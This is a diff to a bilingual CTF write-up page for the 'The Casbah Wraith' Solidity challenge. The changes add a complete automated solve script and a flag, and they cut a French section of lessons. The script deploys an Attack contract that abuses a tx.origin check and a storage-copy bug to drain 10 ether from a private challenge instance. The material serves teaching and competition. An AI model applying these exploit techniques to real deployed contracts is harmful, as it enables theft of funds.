@@ -311,10 +302,10 @@ slot 4: 0x0000...0000</code></pre></div>
 <li><code>POST /launch</code> crée l&rsquo;instance Anvil et renvoie <code>RPC_URL</code>, <code>PRIVKEY</code>, <code>SETUP_CONTRACT_ADDR</code>, <code>WALLET_ADDR</code> ;</li>
 <li>après avoir résolu le contrat, <code>GET /flag</code> renvoie le flag.</li>
 </ul>
-<p>Le script <code>challenges/blockchain/the-casbah-wraith/solve.py</code> automatise tout :</p>
+<p>Le script <code>solve.py</code> fait tout le travail : il résout le PoW, lit <code>TARGET()</code> et <code>playerAddress()</code> sur <code>Setup</code>, déploie <code>Attack</code> avec <code>forge create</code>, appelle <code>exploit()</code> avec <code>cast send</code>, vérifie que le solde cible est à zéro et que <code>isSolved()</code> vaut <code>true</code>, puis demande le flag. On le lance depuis le dossier du challenge :</p>
 <div class="code-block" data-lang="bash"><div class="code-head"><span class="code-lang">bash</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="nb">cd</span><span class="w"> </span>/home/marouane/Downloads/bsidesCTF/challenges/blockchain/the-casbah-wraith
 python3<span class="w"> </span>solve.py</code></pre></div>
-<p>Extrait de l&rsquo;exécution réelle :</p>
+<p>Voici l&rsquo;extrait de l&rsquo;exécution réelle :</p>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>[1] Récupération du challenge PoW
     challenge : s.AAAnEA==.EgK4u9365n1SSuy8tTebuA==
     PoW résolu en 6.6s
@@ -343,24 +334,542 @@ slot 3: 0x0000000000000000000000000000000000000000000000000000000000000000
 slot 4: 0x0000000000000000000000000000000000000000000000000000000000000000
 balance = 0</code></pre></div>
 <p>Le slot 0 contient bien l&rsquo;adresse du contrat <code>Attack</code> (<code>8c4d...9b05</code>), <code>_statementClosed = 1</code>, <code>_descentStage = 2</code> ; le slot 1 est <code>_TRUE_EPITAPH</code> et les champs <code>alcoves.length</code>, <code>ward</code>, <code>seal</code> sont à zéro.</p>
-<p>À noter : le portail renvoie ici le même texte de flag que pour <code>The BSides Secret</code> (id 88), probablement parce que l&rsquo;auteur/infrastructure a réutilisé la même configuration. C&rsquo;est bien la réponse directe du endpoint <code>/flag</code> de <strong>ce</strong> challenge après <code>isSolved() == true</code>.</p>
-<h2 id="5-flag">5. Flag</h2>
+<p>À noter : le portail renvoie ici le même texte de flag que pour <code>The BSides Secret</code> (id 88), probablement parce que l&rsquo;auteur ou l&rsquo;infrastructure a réutilisé la même configuration. C&rsquo;est bien la réponse directe du endpoint <code>/flag</code> de <strong>ce</strong> challenge après <code>isSolved() == true</code>. Au passage, le commentaire <code>// [TODO]: replace with the fixed version: 0.8.28</code> dans <code>CasbahCrypt.sol</code> est trompeur : les métadonnées CBOR du bytecode déployé indiquent <code>solc 0.8.28</code>, et le comportement de copie observé reste exploitable. Ce qui compte, c&rsquo;est le code réellement déployé et son comportement, pas les commentaires.</p>
+<h2 id="le-script-de-resolution">Le script de résolution</h2>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="sd">The Casbah Wraith (blockchain, id 89) — solveur automatique.</span>
+
+<span class="sd">Déroulé :</span>
+<span class="sd">  1. GET /challenge -&gt; PoW pwn.red (même algo que The BSides Secret :</span>
+<span class="sd">     itérer d fois x = 1 ^ pow(x, 2^1277, 2^1279-1)).</span>
+<span class="sd">  2. POST /solution -&gt; débloque le lancement.</span>
+<span class="sd">  3. POST /launch -&gt; récupère RPC_URL, PRIVKEY, SETUP_CONTRACT_ADDR, WALLET_ADDR.</span>
+<span class="sd">  4. On lit TARGET() sur Setup.</span>
+<span class="sd">  5. On déploie le contrat Attack depuis le wallet joueur, puis on appelle</span>
+<span class="sd">     Attack.exploit() depuis ce même wallet :</span>
+<span class="sd">       - submitStatement() : tx.origin == guest, msg.sender == Attack != guest</span>
+<span class="sd">         =&gt; _statementAuthor = Attack ;</span>
+<span class="sd">       - closeStatement()  : msg.sender == Attack == _statementAuthor</span>
+<span class="sd">         =&gt; _statementClosed = true ;</span>
+<span class="sd">       - enterWing(1)      : copie l&#39;aile sud dans _crypt ;</span>
+<span class="sd">       - exhume(0)         : copie le vrai tombeau dans _crypt. La copie du</span>
+<span class="sd">         tableau dynamique vide d&#39;abord l&#39;ancien tableau (les 2 alcôves),</span>
+<span class="sd">         ce qui met ward et seal de la source à zéro avant leur copie.</span>
+<span class="sd">         Les requires passent et les 10 ether sont envoyés au guest.</span>
+<span class="sd">  6. On vérifie Setup.isSolved() == true, puis GET /flag -&gt; flag CTFd.</span>
+
+<span class="sd">Prérequis : python3, requests, gmpy2 (optionnel), forge/cast (Foundry).</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">base64</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">json</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">os</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">subprocess</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">time</span>
+
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+
+<span class="k">try</span><span class="p">:</span>
+    <span class="kn">import</span><span class="w"> </span><span class="nn">gmpy2</span>
+<span class="k">except</span> <span class="ne">ImportError</span><span class="p">:</span>
+    <span class="n">gmpy2</span> <span class="o">=</span> <span class="kc">None</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;https://blockchain-casbah-wraith.challenges.bsides.shellmates.club&quot;</span>
+<span class="n">HERE</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">dirname</span><span class="p">(</span><span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">abspath</span><span class="p">(</span><span class="vm">__file__</span><span class="p">))</span>
+<span class="n">EXPLOIT_DIR</span> <span class="o">=</span> <span class="n">os</span><span class="o">.</span><span class="n">path</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">HERE</span><span class="p">,</span> <span class="s2">&quot;exploit&quot;</span><span class="p">)</span>
+<span class="n">E_S</span> <span class="o">=</span> <span class="p">(</span><span class="mi">1</span> <span class="o">&lt;&lt;</span> <span class="mi">1279</span><span class="p">)</span> <span class="o">-</span> <span class="mi">1</span>
+<span class="n">E_E</span> <span class="o">=</span> <span class="mi">1</span> <span class="o">&lt;&lt;</span> <span class="mi">1277</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">solve_pow</span><span class="p">(</span><span class="n">challenge</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">ver</span><span class="p">,</span> <span class="n">d_b64</span><span class="p">,</span> <span class="n">x_b64</span> <span class="o">=</span> <span class="n">challenge</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;.&quot;</span><span class="p">)</span>
+    <span class="k">assert</span> <span class="n">ver</span> <span class="o">==</span> <span class="s2">&quot;s&quot;</span>
+    <span class="n">d</span> <span class="o">=</span> <span class="nb">int</span><span class="o">.</span><span class="n">from_bytes</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">d_b64</span><span class="p">),</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="n">x</span> <span class="o">=</span> <span class="nb">int</span><span class="o">.</span><span class="n">from_bytes</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">x_b64</span><span class="p">),</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">gmpy2</span> <span class="ow">is</span> <span class="ow">not</span> <span class="kc">None</span><span class="p">:</span>
+        <span class="n">x</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">x</span><span class="p">)</span>
+        <span class="n">e</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">E_E</span><span class="p">)</span>
+        <span class="n">mod</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="n">E_S</span><span class="p">)</span>
+        <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+            <span class="n">x</span> <span class="o">=</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">mpz</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span> <span class="o">^</span> <span class="n">gmpy2</span><span class="o">.</span><span class="n">powmod</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">e</span><span class="p">,</span> <span class="n">mod</span><span class="p">)</span>
+        <span class="n">x</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">x</span><span class="p">)</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="k">for</span> <span class="n">_</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">d</span><span class="p">):</span>
+            <span class="n">x</span> <span class="o">=</span> <span class="mi">1</span> <span class="o">^</span> <span class="nb">pow</span><span class="p">(</span><span class="n">x</span><span class="p">,</span> <span class="n">E_E</span><span class="p">,</span> <span class="n">E_S</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">x</span><span class="o">.</span><span class="n">to_bytes</span><span class="p">((</span><span class="mi">1279</span> <span class="o">+</span> <span class="mi">7</span><span class="p">)</span> <span class="o">//</span> <span class="mi">8</span><span class="p">,</span> <span class="s2">&quot;big&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="s2">&quot;s.&quot;</span> <span class="o">+</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">out</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">run</span><span class="p">(</span><span class="n">cmd</span><span class="p">,</span> <span class="n">cwd</span><span class="o">=</span><span class="kc">None</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">180</span><span class="p">):</span>
+    <span class="n">res</span> <span class="o">=</span> <span class="n">subprocess</span><span class="o">.</span><span class="n">run</span><span class="p">(</span><span class="n">cmd</span><span class="p">,</span> <span class="n">cwd</span><span class="o">=</span><span class="n">cwd</span><span class="p">,</span> <span class="n">capture_output</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">text</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="n">timeout</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">res</span><span class="o">.</span><span class="n">returncode</span> <span class="o">!=</span> <span class="mi">0</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">RuntimeError</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;</span><span class="si">{</span><span class="s1">&#39; &#39;</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">cmd</span><span class="p">[:</span><span class="mi">4</span><span class="p">])</span><span class="si">}</span><span class="s2"> a échoué :</span><span class="se">\n</span><span class="s2">STDOUT:</span><span class="se">\n</span><span class="si">{</span><span class="n">res</span><span class="o">.</span><span class="n">stdout</span><span class="si">}</span><span class="se">\n</span><span class="s2">STDERR:</span><span class="se">\n</span><span class="si">{</span><span class="n">res</span><span class="o">.</span><span class="n">stderr</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">res</span><span class="o">.</span><span class="n">stdout</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">cast</span><span class="p">(</span><span class="o">*</span><span class="n">args</span><span class="p">,</span> <span class="n">cwd</span><span class="o">=</span><span class="kc">None</span><span class="p">):</span>
+    <span class="k">return</span> <span class="n">run</span><span class="p">([</span><span class="s2">&quot;cast&quot;</span><span class="p">,</span> <span class="o">*</span><span class="n">args</span><span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">cwd</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">main</span><span class="p">():</span>
+    <span class="n">session</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+    <span class="n">session</span><span class="o">.</span><span class="n">headers</span><span class="p">[</span><span class="s2">&quot;User-Agent&quot;</span><span class="p">]</span> <span class="o">=</span> <span class="s2">&quot;Mozilla/5.0&quot;</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[1] Récupération du challenge PoW&quot;</span><span class="p">)</span>
+    <span class="n">chal</span> <span class="o">=</span> <span class="n">session</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/challenge&quot;</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span><span class="o">.</span><span class="n">json</span><span class="p">()[</span><span class="s2">&quot;challenge&quot;</span><span class="p">]</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    challenge :&quot;</span><span class="p">,</span> <span class="n">chal</span><span class="p">)</span>
+    <span class="n">t0</span> <span class="o">=</span> <span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span>
+    <span class="n">sol</span> <span class="o">=</span> <span class="n">solve_pow</span><span class="p">(</span><span class="n">chal</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;    PoW résolu en </span><span class="si">{</span><span class="n">time</span><span class="o">.</span><span class="n">time</span><span class="p">()</span><span class="w"> </span><span class="o">-</span><span class="w"> </span><span class="n">t0</span><span class="si">:</span><span class="s2">.1f</span><span class="si">}</span><span class="s2">s&quot;</span><span class="p">)</span>
+
+    <span class="n">r</span> <span class="o">=</span> <span class="n">session</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/solution&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;solution&quot;</span><span class="p">:</span> <span class="n">sol</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">30</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[2] /solution :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">)</span>
+    <span class="n">r</span><span class="o">.</span><span class="n">raise_for_status</span><span class="p">()</span>
+
+    <span class="n">r</span> <span class="o">=</span> <span class="n">session</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/launch&quot;</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">120</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[3] /launch :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">)</span>
+    <span class="n">r</span><span class="o">.</span><span class="n">raise_for_status</span><span class="p">()</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">json</span><span class="p">()</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    réponse launch :&quot;</span><span class="p">,</span> <span class="n">json</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">data</span><span class="p">)[:</span><span class="mi">500</span><span class="p">])</span>
+
+    <span class="n">creds</span> <span class="o">=</span> <span class="p">{}</span>
+    <span class="k">for</span> <span class="n">v</span> <span class="ow">in</span> <span class="n">data</span><span class="o">.</span><span class="n">values</span><span class="p">():</span>
+        <span class="k">if</span> <span class="nb">isinstance</span><span class="p">(</span><span class="n">v</span><span class="p">,</span> <span class="nb">dict</span><span class="p">):</span>
+            <span class="n">creds</span><span class="o">.</span><span class="n">update</span><span class="p">(</span><span class="n">v</span><span class="p">)</span>
+    <span class="n">rpc_url</span> <span class="o">=</span> <span class="n">creds</span><span class="p">[</span><span class="s2">&quot;RPC_URL&quot;</span><span class="p">]</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s2">&quot;</span><span class="si">{ORIGIN}</span><span class="s2">&quot;</span><span class="p">,</span> <span class="n">BASE</span><span class="p">)</span>
+    <span class="n">privkey</span> <span class="o">=</span> <span class="n">creds</span><span class="p">[</span><span class="s2">&quot;PRIVKEY&quot;</span><span class="p">]</span>
+    <span class="n">setup</span> <span class="o">=</span> <span class="n">creds</span><span class="p">[</span><span class="s2">&quot;SETUP_CONTRACT_ADDR&quot;</span><span class="p">]</span>
+    <span class="n">wallet</span> <span class="o">=</span> <span class="n">creds</span><span class="p">[</span><span class="s2">&quot;WALLET_ADDR&quot;</span><span class="p">]</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    RPC    :&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    SETUP  :&quot;</span><span class="p">,</span> <span class="n">setup</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    WALLET :&quot;</span><span class="p">,</span> <span class="n">wallet</span><span class="p">)</span>
+
+    <span class="n">target</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;call&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="n">setup</span><span class="p">,</span> <span class="s2">&quot;TARGET()(address)&quot;</span><span class="p">)</span>
+    <span class="n">player</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;call&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="n">setup</span><span class="p">,</span> <span class="s2">&quot;playerAddress()(address)&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[4] TARGET =&quot;</span><span class="p">,</span> <span class="n">target</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    playerAddress =&quot;</span><span class="p">,</span> <span class="n">player</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    wallet        =&quot;</span><span class="p">,</span> <span class="n">wallet</span><span class="p">)</span>
+
+    <span class="n">bal_before</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;balance&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="n">target</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    balance cible avant =&quot;</span><span class="p">,</span> <span class="n">bal_before</span><span class="p">,</span> <span class="s2">&quot;wei&quot;</span><span class="p">)</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[5] Déploiement du contrat Attack depuis le wallet joueur...&quot;</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">run</span><span class="p">([</span>
+        <span class="s2">&quot;forge&quot;</span><span class="p">,</span> <span class="s2">&quot;create&quot;</span><span class="p">,</span> <span class="s2">&quot;Attack.sol:Attack&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span>
+        <span class="s2">&quot;--private-key&quot;</span><span class="p">,</span> <span class="n">privkey</span><span class="p">,</span>
+        <span class="s2">&quot;--broadcast&quot;</span><span class="p">,</span>
+        <span class="s2">&quot;--constructor-args&quot;</span><span class="p">,</span> <span class="n">target</span><span class="p">,</span>
+    <span class="p">],</span> <span class="n">cwd</span><span class="o">=</span><span class="n">EXPLOIT_DIR</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">240</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">out</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;Deployed to:\s*(0x[0-9a-fA-F]</span><span class="si">{40}</span><span class="s2">)&quot;</span><span class="p">,</span> <span class="n">out</span><span class="p">)</span>
+    <span class="k">if</span> <span class="ow">not</span> <span class="n">m</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;Impossible de récupérer l&#39;adresse de Attack.&quot;</span><span class="p">)</span>
+    <span class="n">attack</span> <span class="o">=</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    Attack =&quot;</span><span class="p">,</span> <span class="n">attack</span><span class="p">)</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[6] Appel de Attack.exploit() depuis le wallet joueur...&quot;</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;send&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="s2">&quot;--private-key&quot;</span><span class="p">,</span> <span class="n">privkey</span><span class="p">,</span> <span class="n">attack</span><span class="p">,</span> <span class="s2">&quot;exploit()&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    tx :&quot;</span><span class="p">,</span> <span class="n">out</span><span class="o">.</span><span class="n">splitlines</span><span class="p">()[</span><span class="mi">0</span><span class="p">]</span> <span class="k">if</span> <span class="n">out</span> <span class="k">else</span> <span class="s2">&quot;ok&quot;</span><span class="p">)</span>
+
+    <span class="n">bal_after</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;balance&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="n">target</span><span class="p">)</span>
+    <span class="n">solved</span> <span class="o">=</span> <span class="n">cast</span><span class="p">(</span><span class="s2">&quot;call&quot;</span><span class="p">,</span> <span class="s2">&quot;--rpc-url&quot;</span><span class="p">,</span> <span class="n">rpc_url</span><span class="p">,</span> <span class="n">setup</span><span class="p">,</span> <span class="s2">&quot;isSolved()(bool)&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    balance cible après =&quot;</span><span class="p">,</span> <span class="n">bal_after</span><span class="p">,</span> <span class="s2">&quot;wei&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    isSolved =&quot;</span><span class="p">,</span> <span class="n">solved</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">solved</span> <span class="o">!=</span> <span class="s2">&quot;true&quot;</span><span class="p">:</span>
+        <span class="k">raise</span> <span class="ne">SystemExit</span><span class="p">(</span><span class="s2">&quot;Le contrat n&#39;est pas marqué résolu.&quot;</span><span class="p">)</span>
+
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;[7] GET /flag ...&quot;</span><span class="p">)</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">session</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/flag&quot;</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">30</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;    /flag :&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">status_code</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s2">&quot;shellmates\{[^}]+\}&quot;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">)</span>
+    <span class="k">if</span> <span class="n">m</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;</span><span class="se">\n</span><span class="s2">FLAG:&quot;</span><span class="p">,</span> <span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">0</span><span class="p">))</span>
+    <span class="k">else</span><span class="p">:</span>
+        <span class="nb">print</span><span class="p">(</span><span class="s2">&quot;Pas de flag dans la réponse /flag&quot;</span><span class="p">)</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">main</span><span class="p">()</span></code></pre></div>
+<h2 id="le-flag">Le flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{TrUst_bYt3COD3_Not_coMp1LEr_Prom1Ses}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</h2>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p>Shellmates&rsquo; event reserve is locked inside an on-chain Casbah archive.
+Verify the archive&rsquo;s protections and recover the funds.</p>
 <ul>
-<li><strong><code>tx.origin</code> n&rsquo;est pas une authentification fiable.</strong> Un contrat appelé par le joueur hérite du <code>tx.origin</code> du joueur. Ici, <code>require(tx.origin == guest)</code> combiné à <code>require(msg.sender != guest)</code> est fait pour être contourné par un contrat intermédiaire. Pour identifier l&rsquo;appelant, on utilise <code>msg.sender</code>, jamais <code>tx.origin</code>.</li>
-<li><strong>Une copie de struct storage → storage n&rsquo;est pas atomique.</strong> <code>_crypt = _crypt.alcoves[i]</code> fait une copie profonde membre par membre. Quand la source appartient au tableau de la destination, les redimensionnements et copies intermédiaires modifient la source pendant la copie.</li>
-<li><strong>Le redimensionnement d&rsquo;un tableau dynamique efface les anciens éléments.</strong> Dans <code>exhume(0)</code>, passer le tableau destination de 2 à 0 met à zéro les anciens slots — c&rsquo;est-à-dire précisément les <code>ward</code> et <code>seal</code> de la source — avant leur copie. D&rsquo;où des champs magiquement à zéro.</li>
-<li><strong>L&rsquo;ordre des membres copiés compte.</strong> <code>epitaph</code> est copié avant le tableau, donc il garde la bonne valeur (<code>TRUE_EPITAPH</code>), tandis que <code>ward</code> et <code>seal</code> sont lus après le nettoyage et deviennent zéro.</li>
-<li><strong><code>private</code> ne veut pas dire secret sur une blockchain.</strong> Tout l&rsquo;état (slots) est lisible via <code>eth_getStorageAt</code> / <code>cast storage</code>. De même, le commentaire <code>// [TODO]: replace with the fixed version: 0.8.28</code> dans le source est trompeur : les métadonnées CBOR du bytecode déployé indiquent <code>solc 0.8.28</code>, et le comportement de copie observé reste exploitable. Le code réellement déployé et son comportement font foi, pas les commentaires.</li>
-<li><strong>Reproduire localement paie.</strong> Déployer les contrats sur Anvil/Forge avec un contrat de debug et dumper les slots permet de comprendre exactement ce que fait la copie, puis de transposer l&rsquo;exploit sur l&rsquo;instance distante.</li>
+<li><a href="https://blockchain-casbah-wraith.challenges.bsides.shellmates.club/" target="_blank" rel="noopener noreferrer">Play</a></li>
 </ul>
-<h2 id="fichiers">Fichiers</h2>
+<p><strong>Author:</strong> 0xkryvon</p>
+</blockquote>
+<p>We&rsquo;re given two Solidity contracts, <code>CasbahCrypt.sol</code> and <code>Setup.sol</code>, along with a web portal that spins up a private Anvil instance per player behind a Proof-of-Work and exposes a <code>/flag</code> endpoint to call once the challenge is solved. The portal works the same way as the one from <code>The BSides Secret</code>.</p>
+<p>The goal is simple to state: <strong>drain the 10 ether (<code>PRIZE_CHEST</code>) held by <code>CasbahCrypt</code></strong>. The <code>Setup</code> contract considers the challenge solved as soon as:</p>
+<div class="code-block" data-lang="solidity"><div class="code-head"><span class="code-lang">solidity</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kt">function</span><span class="w"> </span><span class="nv">isSolved</span><span class="p">()</span><span class="w"> </span><span class="kt">external</span><span class="w"> </span>view<span class="w"> </span><span class="kt">returns</span><span class="w"> </span><span class="p">(</span><span class="kt">bool</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="kt">return</span><span class="w"> </span><span class="kt">address</span><span class="p">(</span>TARGET<span class="p">).</span>balance<span class="w"> </span><span class="o">==</span><span class="w"> </span><span class="m m-Decimal">0</span><span class="p">;</span>
+<span class="p">}</span></code></pre></div>
+<p><code>CasbahCrypt</code> is built around an archive-and-tombs metaphor: a <code>Tomb</code> holds an epitaph, a dynamic array of nested alcoves, a <code>ward</code> and a <code>seal</code>. The constructor funds the contract with 10 ether, creates a root with two wings (north and south), each containing two alcoves, and marks the tombs with <code>_seedTomb</code>, which sets <code>ward = 1</code> and computes <code>seal = keccak256(abi.encode(epitaph, 0xB51D35))</code>. To recover the funds we have to get past two successive protections.</p>
